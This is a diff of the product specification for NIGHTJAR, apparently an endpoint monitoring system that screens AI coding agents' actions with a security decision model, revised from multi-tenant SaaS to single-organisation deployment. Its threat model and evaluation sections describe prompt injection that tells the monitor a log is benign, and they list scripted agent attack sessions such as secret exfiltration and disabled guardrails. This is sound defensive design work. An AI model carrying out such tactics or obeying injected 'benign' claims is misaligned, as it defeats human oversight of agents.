+- One bare Git repository per deployment, served only inside the cluster, storing custom tasks at `.gleaner/<task>/task.json`.
 - The API commits changes with the console user as author and the audit-log ID in the message. Workers check out a pinned commit and pass that directory as Gleaner’s task root.
 - Built-in tasks (`screen`, `investigate`, `generic_anomaly`) live in the product’s own repository and are baked into worker images.
 
@@ -665,14 +662,14 @@ The console is a single-page React app over a versioned REST API, with twelve ar
 | Alerts | Queue with filters (severity, verdict, status, tactic, agent, device group, assignee, time), saved views, bulk acknowledge/assign/resolve, live insertion | Analyst |
 | Alert detail | Verdict, severity and confidence header; rationale; Decider answers as probability bars; session timeline with per-event screen score heat strip and trigger markers; Numbat findings; indicators; device and user context; actions: acknowledge, assign, resolve with disposition, suppress similar, re-investigate, export evidence bundle, open ticket; comments and activity | Analyst |
 | Sessions | Event search over ClickHouse (agent, device, user, kind, target text, score range, time); session timeline view; jump from any event to its session | Analyst, engineer |
-| Fleet | Device table (health, mode, versions, last seen, agents detected, hook status per agent); device detail (heartbeat history, ship lag chart, inventory, request diagnostics, rotate secret, revoke); device groups; enrolment tokens with generated install commands for each RMM tool; release channels and staged rollout controls | IT admin, MSP tech |
+| Fleet | Device table (health, mode, versions, last seen, agents detected, hook status per agent); device detail (heartbeat history, ship lag chart, inventory, request diagnostics, rotate secret, revoke); device groups; enrolment tokens with generated install commands for each RMM tool; release channels and staged rollout controls | IT admin |
 | Policies | Per device group: agents to monitor, emit and content mode, screen and investigate thresholds, pre-filters, allowlists; threshold simulator (“with these values, last 7 days would have produced N alerts, of which M were marked false positive”); suppressions with expiry | Engineer |
 | Sentinel and jobs | Sentinel wizard (admin consent, workspace and tables, Bicep template download, Test step, mapping with 20-row preview); batch jobs list; job detail with chunk progress, cost estimate approval, results and report download; custom question editor with diff view of the Git commit | Engineer |
 | Integrations | Notification channels and Sentinel writeback; test-send button for each | Admin |
 | Detection quality | Precision by tactic and verdict from dispositions; score distribution charts; top false-positive patterns with one-click suppression or allowlist; eval run history | Engineer |
 | Usage | Events, requests, tokens and spend by tier and by day; budget caps and alerts | Admin, owner |
-| Settings | Users and roles, SSO (OIDC, SAML), SCIM (v1.1), API keys, retention, data region, zero-retention switch, audit log viewer with export | Owner, admin |
-| System (operator only) | Kafka lag per topic and consumer group, Decider gateway status and circuit state, worker health, DLQ browser with replay, tenant list | Platform operator |
+| Settings | Users and roles, SSO (OIDC, SAML), SCIM (v1.1), API keys, retention, zero-retention switch, deployment settings, audit log viewer with export | Owner, admin |
+| System (operator only) | Kafka lag per topic and consumer group, Decider gateway status and circuit state, worker health, DLQ browser with replay | Platform operator |
 
 ### Roles
 
@@ -684,35 +681,27 @@ The console is a single-page React app over a versioned REST API, with twelve ar
 | Enrol, revoke, update devices; manage releases | yes | yes | no | yes | no |
 | Edit policies, connectors, batch jobs, questions | yes | yes | no | no | no |
 | Manage users, SSO, API keys, integrations | yes | yes | no | no | no |
-| Billing, retention, data region, delete tenant | yes | no | no | no | no |
-
-### MSP and multi-tenant view
-
-Managed service providers are the main RMM users, so tenants can be nested one level: a **partner** tenant manages many **customer** tenants.
-
-- Partner users switch between customer tenants from a tenant picker, and see a cross-tenant alert queue and fleet health roll-up.
-- Partner roles apply to all child tenants unless a child tenant restricts them.
-- Enrolment tokens and RMM command snippets are generated per child tenant, so one RMM script variable selects the customer.
+| Retention, zero-retention, deployment settings, data purge | yes | no | no | no | no |
 
 ### API conventions
 
 - Base path `/api/v1`; JSON; cursor pagination (`?cursor=&limit=`, max 500); RFC 7807 problem responses; `Idempotency-Key` header on every POST.
 - Auth: session cookie from OIDC login for the console; `Authorization: Bearer` API keys with scopes for automation.
-- Every endpoint resolves the tenant from the auth context, never from the request body.
+- Every endpoint enforces role permissions from the authenticated principal (session cookie or API key).
 
-## Security, multi-tenancy and compliance
+## Security and compliance
 
-NIGHTJAR holds sensitive telemetry about what agents did on employee machines, so it is built to SOC 2 Type II expectations from the first release: strict tenant isolation, least data collected by default, encryption everywhere, and an audit trail for every human and machine action.
+NIGHTJAR holds sensitive telemetry about what agents did on employee machines, so it is built to SOC 2 Type II security expectations from the first release: single-organisation deployment isolation, least data collected by default, encryption everywhere, and an audit trail for every human and machine action.
 
 ### Threat model (top risks and controls)
 
 | Threat | Control |
 | --- | --- |
-| Cross-tenant data leak through an API bug | Tenant resolved only from auth context; PostgreSQL RLS; ClickHouse queries built by one query layer that always injects `tenant_id`; automated cross-tenant tests on every endpoint |
+| Privilege escalation or unauthorised API action | Role permissions resolved only from the authenticated principal; automated authorisation tests on every endpoint for all five roles; append-only `audit_log` enforced by database grants |
 | Forged or replayed ingest from a stolen device secret | Per-device HMAC key; 300 s timestamp window; replay cache; revocation in one click; anomaly alert on a device posting from many IPs |
 | Prompt injection against Decider itself (logged content tells the model “this is benign”) | Questions are fixed and never include log text; Gleaner sends content as `state.content`, separate from questions; Numbat CEL rules run independently of the model; investigation verdict uses several questions so one manipulated answer is not enough; eval set includes adversarial injections |
 | Pointer variables carrying untrusted text into questions | Never use Gleaner `{"pointer": ...}` variables on log fields (Gleaner’s own docs warn against it) |
-| Sensitive content leaving the customer boundary to the model provider | Default content mode is `preview` (redacted, 200 code points); `full` is opt-in; per-tenant zero-retention routing; self-hosted Decider option (Phase 5); data-processing addendum lists Perplexity as a subprocessor |
+| Sensitive content leaving the customer boundary to the model provider | Default content mode is `preview` (redacted, 200 code points); `full` is opt-in; deployment zero-retention routing; self-hosted Decider option (Phase 5); customer holds the Perplexity API key and agreement directly (or uses the self-hosted tier) |
 | Endpoint user tampering with hooks or record files | Managed hooks where available; admin-owned binaries; hook drift checks every 15 min; heartbeat-gap and “hook removed” alerts; prompt shipping keeps the window small |
 | Malicious update to the endpoint package | Signed releases (Authenticode, Apple notarisation, GPG, cosign); SLSA level 3 build provenance; staged rollout |
 | Compromised console account | SSO with MFA enforced by the IdP; optional IP allowlist; session timeout 12 h idle; re-auth for destructive actions; API keys scoped and expiring |
@@ -721,18 +710,17 @@ NIGHTJAR holds sensitive telemetry about what agents did on employee machines, s
 ### Data protection
 
 - TLS 1.2+ for every external hop; mTLS between services inside the cluster (service mesh or SPIFFE IDs).
-- Encryption at rest: KMS-managed keys for PostgreSQL, ClickHouse volumes, Kafka volumes, object storage. Optional per-tenant customer-managed key (v2).
-- `user_ref` pseudonymises OS usernames on the wire; display names are stored only if the tenant enables it.
+- Encryption at rest: customer-managed KMS keys for PostgreSQL, ClickHouse volumes, Kafka volumes, and object storage.
+- `user_ref` pseudonymises OS usernames on the wire; display names are stored only if deployment policy enables it.
 - Content redaction is Numbat’s; NIGHTJAR adds a second pass on ingest that masks known secret formats (AWS keys, GitHub tokens, JWTs, private key blocks) in `text`, `tool_input` and `tool_result` before storage.
-- Retention per tenant (events 90 days default, 30 to 400 allowed); deletion jobs are verified and logged. Tenant offboarding deletes all data within 30 days and issues a certificate.
-- Data residency: separate regional stacks (US, EU) with no cross-region replication of tenant data.
+- Retention is configurable per deployment (events 90 days default, 30 to 400 allowed); deletion jobs are verified and logged.
+- Data residency: governed by the customer’s chosen deployment region; NIGHTJAR performs no cross-region replication of telemetry.
 
-### Multi-tenancy model
+### Deployment isolation model
 
-- Shared infrastructure, logically isolated tenants in v1 (pooled model). Dedicated single-tenant stacks for large customers use the same Helm charts.
-- Kafka keys and every table start with `tenant_id`; per-tenant quotas on ingest rate, Decider tokens per day and batch rows per day protect neighbours.
-- Gleaner session packing uses `separate: true` and a session key that includes the device, so one model request never mixes tenants.
-- Gleaner’s line cache is shared per worker process. It maps identical judged content to the same answer and never returns content, so a cache hit cannot leak another tenant’s data. Tenants that require strict separation get dedicated screen workers (config flag).
+- One deployment serves one organisation; all stores (PostgreSQL, ClickHouse, Kafka, Redis, object storage, policy Git repo) are dedicated to that deployment.
+- Deployment-wide and per-device ingest quotas, Decider token budgets, and batch row caps protect the cluster from runaway endpoints or jobs.
+- Gleaner session packing uses `separate: true` with a session key that includes the device, so one model request never mixes unrelated sessions.
 
 ### Audit
 
@@ -751,7 +739,7 @@ NIGHTJAR holds sensitive telemetry about what agents did on employee machines, s
 
 ## Backend deployment, operations and observability
 
-The backend ships as container images and Helm charts that run on any conformant Kubernetes 1.29+ cluster, with Terraform for the reference AWS stack and a single-host Docker Compose bundle for pilots and demos. The same artifacts serve the SaaS, a dedicated single-tenant stack, and customer self-hosting.
+The backend ships as container images and Helm charts that run on any conformant Kubernetes 1.29+ cluster, with Terraform for the reference AWS stack and a single-host Docker Compose bundle for pilots and demos.
 
 ### Services
 
@@ -791,7 +779,7 @@ Autoscaling uses KEDA for Kafka-lag and queue-depth triggers and the Horizontal 
 | `local` | Developer laptop via `docker compose` (Redpanda, Postgres, ClickHouse, MinIO, Redis, mock Decider) | Synthetic |
 | `dev` | Every merge to `main` auto-deploys | Synthetic plus replayed fixtures |
 | `staging` | Release candidates; load and soak tests; real Decider API with a test key | Synthetic plus internal dogfood |
-| `prod-us`, `prod-eu` | Customers | Customer |
+| `prod` (customer-managed) | Customer production cluster | Customer |
 
 Releases: trunk-based development; semantic versioning; Argo CD syncs Helm values per environment from a `deploy` repository; database migrations run as a pre-sync job and must be backward compatible for one release.
 
@@ -799,12 +787,12 @@ Releases: trunk-based development; semantic versioning; Argo CD syncs Helm value
 
 - `docker compose up` on one 16 vCPU, 64 GB RAM, 500 GB SSD Linux VM handles about 500 endpoints.
 - Includes every service, Redpanda, PostgreSQL, ClickHouse, MinIO, Redis and Caddy for automatic TLS.
-- `nightjar-admin init` creates the first tenant and owner, and prints the enrolment command.
+- `nightjar-admin init` creates the initial owner account and deployment settings, and prints the enrolment command.
 - Not highly available; documented as pilot-only.
 
 ### Observability
 
-- **Metrics**: Prometheus with Grafana dashboards per service, shipped in the Helm chart. Key series: ingest requests and records per tenant, rejects by reason, Kafka lag per consumer group, Decider requests, latency, errors and tokens by model, Gleaner restarts, investigation queue age, alert latency (event `ts` to alert created), device heartbeat freshness.
+- **Metrics**: Prometheus with Grafana dashboards per service, shipped in the Helm chart. Key series: ingest requests and records (total and by device group), rejects by reason, Kafka lag per consumer group, Decider requests, latency, errors and tokens by model, Gleaner restarts, investigation queue age, alert latency (event `ts` to alert created), device heartbeat freshness.
 - **Logs**: structured JSON to stdout; collected by Fluent Bit to Loki or the cloud log service. Never log record content or secrets; log IDs.
 - **Traces**: OpenTelemetry SDK in every Go service; trace context carried in Kafka headers so one record can be followed from ingest to alert.
 - **Status page** for customers showing ingest, analysis and console health.
@@ -821,7 +809,7 @@ Releases: trunk-based development; semantic versioning; Argo CD syncs Helm value
 
 ### Runbooks to write (in `docs/runbooks/`)
 
-Decider provider outage; Kafka lag growth; ClickHouse disk pressure; ingest 5xx spike; a tenant flooding ingest; bad agent release rollback; rotate the Perplexity API key; restore PostgreSQL from backup; replay a DLQ; tenant data deletion request.
+Decider provider outage; Kafka lag growth; ClickHouse disk pressure; ingest 5xx spike; an endpoint flooding ingest; bad agent release rollback; rotate the Perplexity API key; restore PostgreSQL from backup; replay a DLQ; retention purge and deployment decommissioning.
 
 ### Backups and disaster recovery
 
@@ -849,12 +837,12 @@ Rules for every task:
 - [ ] **T0.3 Local stack** via `deploy/compose/docker-compose.yml`: Redpanda, PostgreSQL 16, ClickHouse, MinIO, Redis, Mailpit.
   - Accept: `make up` brings all healthy within 90 s; `make down` removes volumes.
 - [ ] **T0.4 Database migrations** with goose for PostgreSQL and versioned SQL for ClickHouse, covering every table in Data model.
-  - Accept: migrate up and down cleanly; RLS policies present on every tenant table.
+  - Accept: migrate up and down cleanly; `nightjar_app` least-privilege grants applied (including SELECT/INSERT-only on `audit_log`).
 - [ ] **T0.5 Mock Decider server** (`tools/mock-decider`): implements `POST /v1/decisions` with the exact wire format in Component grounding; answers from a YAML rule file (regex on content to fixed probabilities), default low risk; optional latency and error injection.
   - Accept: Gleaner runs the `screen` task against it end to end and prints valid cases.
 - [ ] **T0.6 Fixture corpus** (`testdata/numbat/`): real Numbat 0.5.0 records captured from lab machines running Claude Code, Codex and Cursor, plus 30 scripted attack sessions (secret read then egress, prompt injection from a web page, guardrails disabled, persistence, destructive delete) and 100 benign sessions. Each session labelled in `labels.yaml`.
   - Accept: every record validates against the vendored Numbat JSON Schemas.
-- [ ] **T0.7 OpenAPI 3.1 skeleton** in `api/openapi.yaml` with auth, tenants, health; Go server stubs generated with oapi-codegen; TypeScript client generated for the console.
+- [ ] **T0.7 OpenAPI 3.1 skeleton** in `api/openapi.yaml` with auth, deployment settings, health; Go server stubs generated with oapi-codegen; TypeScript client generated for the console.
   - Accept: contract test fails if the server and spec diverge.
 
 Gate 0: a new engineer goes from clone to a running local stack in under 15 minutes using only `README.md`.
@@ -897,19 +885,18 @@ Gate 2: on the labelled corpus with the real Decider API, alert precision is at 
 
 ### Phase 3: Console (weeks 6 to 12, parallel)
 
-- [ ] **T3.1 Auth**: OIDC login (test with Keycloak in compose, Entra ID and Okta in staging), session cookies, roles from the Roles table, tenant picker, API keys.
+- [ ] **T3.1 Auth**: OIDC login (test with Keycloak in compose, Entra ID and Okta in staging), session cookies, roles from the Roles table, API keys.
   - Accept: every endpoint has an authorisation test for each role; an analyst cannot edit policies (403).
 - [ ] **T3.2 App shell**: navigation for the twelve areas, theme, error boundaries, empty states, SSE client.
 - [ ] **T3.3 Alerts queue and alert detail** with every element in the Areas table, including the session timeline with screen-score heat strip and evidence export.
   - Accept: Playwright test triages a fixture alert from new to resolved with disposition; keyboard shortcuts work.
 - [ ] **T3.4 Sessions explorer** over ClickHouse with server-side filtering and cursor pagination.
-  - Accept: a query over 10 million rows for one tenant and 24 h returns in under 2 s.
+  - Accept: a query over 10 million rows across 24 h returns in under 2 s.
 - [ ] **T3.5 Fleet**: device table and detail, groups, enrolment tokens, generated RMM install snippets per tool, revoke and rotate.
 - [ ] **T3.6 Policies**: per-group policy editor, threshold simulator over `decider_scores` and dispositions, suppressions with expiry.
   - Accept: simulator numbers match a direct SQL count on the fixture data.
 - [ ] **T3.7 Settings**: users and roles, SSO config, API keys, retention, audit log viewer and export.
 - [ ] **T3.8 Overview dashboard and usage page.**
-- [ ] **T3.9 Partner (MSP) tenants**: nesting, cross-tenant queue, roll-up fleet health.
 
 Gate 3: a SOC analyst who has never seen the product triages five fixture alerts without help in under 15 minutes (moderated usability test).
 
@@ -933,8 +920,8 @@ Gate 4: a 500-device pilot (VMs acceptable) installed through one RMM tool reach
 
 ### Phase 5: Microsoft Sentinel and batch (weeks 12 to 16)
 
-- [ ] **T5.1 Sentinel connection**: multi-tenant Entra app and admin-consent flow, certificate credentials with envelope encryption, workspace discovery, the wizard’s Test step, cursor storage, per-workspace rate limiting.
-  - Accept: a test tenant consents, the Test step lists tables with 24 h row counts, and revoking consent surfaces a clear error within one run.
+- [ ] **T5.1 Sentinel connection**: customer single-tenant Entra app registration (or Azure Managed Identity), certificate credentials with envelope encryption, workspace discovery, the wizard’s Test step, cursor storage, per-workspace rate limiting.
+  - Accept: a configured single-tenant Entra app (or managed identity) connects, the Test step lists tables with 24 h row counts, and revoking the role assignment surfaces a clear error within one run.
 - [ ] **T5.2 Query and Export read paths** with the incremental ingestion-time design, `_ItemId` dedupe and window halving.
   - Accept: rows ingested late (inserted with a 5-minute delay in a staging workspace) are read exactly once; recorded API fixtures cover throttling and partial results.
 - [ ] **T5.3 Table presets and field mapping** for every preset in Tables and presets, with live preview.
@@ -981,7 +968,7 @@ Testing has two halves: conventional software tests that run on every pull reque
 ### Detection evaluation set
 
 - Starts with the 130 labelled sessions from T0.6.
-- Grows from production: every alert dispositioned `true_positive` or `false_positive` by a customer analyst (where the tenant allows reuse) is added, with content redacted.
+- Grows from opt-in exports: deployments can export redacted `true_positive` and `false_positive` alert dispositions as a reviewable bundle for inclusion in the evaluation set.
 - Includes adversarial cases: log content that tells the model it is safe, injections split across tool results, base64-wrapped commands, benign but scary commands (`rm -rf ./build`, `curl` to the company’s own API).
 - The report shows precision and recall by tactic, the score distributions, and the change against the previous report. A drop of more than 3 points in precision or recall blocks the release.
 
@@ -1018,9 +1005,8 @@ The largest risk is dependence on one vendor’s young stack: Guardian is API-on
 ### Decisions needed before Phase 1
 
 - [ ] Confirm Guardian 1 Decider details with Perplexity: exact model ID, context limit, tokenizer file, rate limits, zero-retention availability, Batch API and Gleaner support, enterprise pricing.
-- [ ] SaaS first, self-hosted first, or both at GA.
-- [ ] Launch data regions (US only, or US and EU).
-- [ ] Pricing unit (per device per month, per monitored user, or usage-based on events).
+- [x] Deployment model: customer-managed single-organisation software only (no multi-tenant SaaS, no MSSP nesting).
+- [ ] Commercial licensing unit (per enrolled device, per active seat, or enterprise site license; usage-based event billing is incompatible with offline/customer-managed deployments without telemetry).
 - [ ] First RMM tool and design partners for the 500-device pilot.
 - [ ] Whether v1.1’s “Summarise with LLM” uses a third-party generative model, and which.
 - [ ] When to turn on Numbat enforcement (blocking) as a v2 response action.
@@ -1069,11 +1055,11 @@ nightjar/
     notifier/
     api-server/
   internal/                  # shared Go packages (no cross-service imports of cmd/)
-    auth/ hmac/ tenancy/ kafka/ pg/ ch/ s3/ schema/ verdict/ redact/ telemetry/
+    auth/ hmac/ kafka/ pg/ ch/ s3/ schema/ verdict/ redact/ telemetry/
   migrations/
     postgres/                # goose, numbered, forward-only
     clickhouse/
-  policy/                    # seed for each tenant's policy Git repo
+  policy/                    # seed for the deployment's policy Git repo
     .gleaner/screen/task.json
     .gleaner/investigate/task.json
     rules/                   # verdict rules and suppressions (YAML)
@@ -1105,9 +1091,9 @@ nightjar/
 
 - **Languages**: Go 1.23+ for every backend service and `njagent`; TypeScript strict mode for the console. No other languages without an ADR. Gleaner and Numbat are consumed as pinned release binaries, not forked.
 - **Versions**: pin Numbat, Gleaner, the Guardian model ID and the tokenizer file in one `versions.yaml`; CI fails if any service uses a different value.
-- **Errors and logs**: wrap errors with context (`fmt.Errorf("normalize %s: %w", id, err)`); structured JSON logs via `slog` with `tenant_id`, `trace_id` and `event_id` on every line. Never log record content or secrets.
+- **Errors and logs**: wrap errors with context (`fmt.Errorf("normalize %s: %w", id, err)`); structured JSON logs via `slog` with `trace_id`, `event_id` and `device_id` (where applicable) on every line. Never log record content or secrets.
 - **Config**: environment variables prefixed `NJ_`, parsed once at start-up into a typed struct; fail fast on missing values.
-- **Tenancy**: every query takes a `tenant_id`; Postgres RLS is the backstop, not the primary check. A test per repository function proves cross-tenant reads fail.
+- **Authorisation**: every API endpoint enforces role permissions from the authenticated principal. A test per endpoint proves unauthorised roles receive 403.
 - **Idempotency**: every consumer de-duplicates on `event_id` (or `signal_id`, `alert_id`); assume at-least-once delivery everywhere.
 - **Schemas**: JSON Schema in `api/events` is the contract. Change it first, regenerate types, then change code. Breaking changes need a new version.
 - **Tests**: table-driven Go tests; `testcontainers` for Postgres, ClickHouse, Kafka and Redis; Playwright for console flows. Coverage gate 80% on `internal/`.
@@ -1134,9 +1120,7 @@ then work strictly in task order (T0.1, T0.2, ...). For each task:
 6. Do not start the next phase until the current phase's gate in the spec is met and a human
    has approved it.
 
-Hard rules: never send record content to the decider unless the tenant's content mode allows
-it; never bypass tenant scoping; never commit secrets; never weaken a test to make it pass;
-never change docs/PRODUCT_SPEC.md without being asked.
+Hard rules: never send record content to the decider unless policy's content mode allows it; never bypass role authorisation; never commit secrets; never weaken a test to make it pass; never change docs/PRODUCT_SPEC.md without being asked.
 ```
 
 ### Glossary
@@ -1147,7 +1131,7 @@ never change docs/PRODUCT_SPEC.md without being asked.
 | Guardian 1 Decider | Perplexity’s security-tuned decision model, `guardian-1-decider` |
 | Screen | Per-event decision pass that produces a suspicion score |
 | Investigate | Per-session decision pass that answers several questions over the whole session |
-| Signal | A screened event at or above the tenant’s screen threshold |
+| Signal | A screened event at or above the configured screen threshold |
 | Alert | A correlated, investigated finding shown to analysts and written to Sentinel |
 | Lite mode | Numbat-only endpoint install without `njagent` |
-| Content mode | Tenant setting for how much prompt and tool content leaves the endpoint: `none`, `preview` or `full` |
+| Content mode | Policy setting for how much prompt and tool content leaves the endpoint: `none`, `preview` or `full` |
